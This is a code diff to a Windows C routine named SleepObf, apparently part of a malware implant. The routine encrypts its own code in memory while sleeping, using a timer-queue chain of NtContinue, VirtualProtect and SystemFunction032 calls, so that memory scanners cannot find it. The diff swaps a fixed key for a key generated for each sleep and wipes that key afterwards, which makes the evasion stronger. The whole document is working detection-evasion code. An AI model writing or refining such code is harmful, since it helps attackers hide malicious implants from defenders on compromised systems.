@@ -3,11 +3,26 @@
 #include "Memory.h"
 #include "Syscalls.h"
 
-static BYTE g_KeyBytes[16] = {
-    0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55,
-    0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55
-};
-static USTRING g_Key = { 16, 16, g_KeyBytes };
+/** @brief 生成每次休眠周期独立的 16 字节动态密钥（基于 TSC 与栈地址熵混合） */
+static VOID GenerateEphemeralKey(BYTE keyBuf[16]) {
+    DWORD64 state = __rdtsc() ^ (DWORD64)(ULONG_PTR)keyBuf ^ 0x9E3779B97F4A7C15ULL;
+    for (DWORD i = 0; i < 2; i++) {
+        state ^= state >> 12;
+        state ^= state << 25;
+        state ^= state >> 27;
+        DWORD64 val = state * 0x2545F4914F6CDD1DULL;
+        for (DWORD b = 0; b < 8; b++) {
+            keyBuf[i * 8 + b] = (BYTE)((val >> (b * 8)) & 0xFF);
+        }
+    }
+}
+
+/** @brief 使用 volatile 擦除栈上的临时密钥缓冲 */
+static VOID WipeKeyBuffer(volatile BYTE* buf, SIZE_T len) {
+    for (SIZE_T i = 0; i < len; i++) {
+        buf[i] = 0;
+    }
+}
 
 /** @brief Timer 回调函数：触发指定内核事件以同步上下文捕获或唤醒主线程 */
 static VOID NTAPI EventSet(PVOID Parameter, BOOLEAN TimerOrWaitFired) {
@@ -68,11 +83,14 @@ VOID SleepObf(DWORD time) {
                 ProtRW.R8  = PAGE_READWRITE;
                 ProtRW.R9  = (DWORD64)&ProtVal;
 
-                USTRING t = { Text.size, Text.size, Text.addr };
+                BYTE    keyBytes[16] = { 0 };
+                GenerateEphemeralKey(keyBytes);
+                USTRING key = { 16, 16, keyBytes };
+                USTRING t   = { Text.size, Text.size, Text.addr };
 
                 Encode.Rip = (DWORD64)API.SystemFunction032;
                 Encode.Rcx = (DWORD64)&t;
-                Encode.Rdx = (DWORD64)&g_Key;
+                Encode.Rdx = (DWORD64)&key;
 
                 ToSleep.Rip = (DWORD64)API.WaitForSingleObjectEx;
                 ToSleep.Rcx = (DWORD64)(LONG_PTR)-1;
@@ -81,7 +99,7 @@ VOID SleepObf(DWORD time) {
 
                 Decode.Rip = (DWORD64)API.SystemFunction032;
                 Decode.Rcx = (DWORD64)&t;
-                Decode.Rdx = (DWORD64)&g_Key;
+                Decode.Rdx = (DWORD64)&key;
 
                 ProtRX.Rip = (DWORD64)API.VirtualProtect;
                 ProtRX.Rcx = (DWORD64)Text.addr;
@@ -102,6 +120,7 @@ VOID SleepObf(DWORD time) {
                 API.RtlCreateTimer(hTimerQueue, &hTimer[7], (WAITORTIMERCALLBACK)(PVOID)API.NtContinue, &Awaking, 600, 0, 0x00000020);
 
                 API.WaitForSingleObjectEx(EvtAwake, 0xFFFFFFFF, FALSE);
+                WipeKeyBuffer(keyBytes, sizeof(keyBytes));
             }
 
             if (EvtWait) {
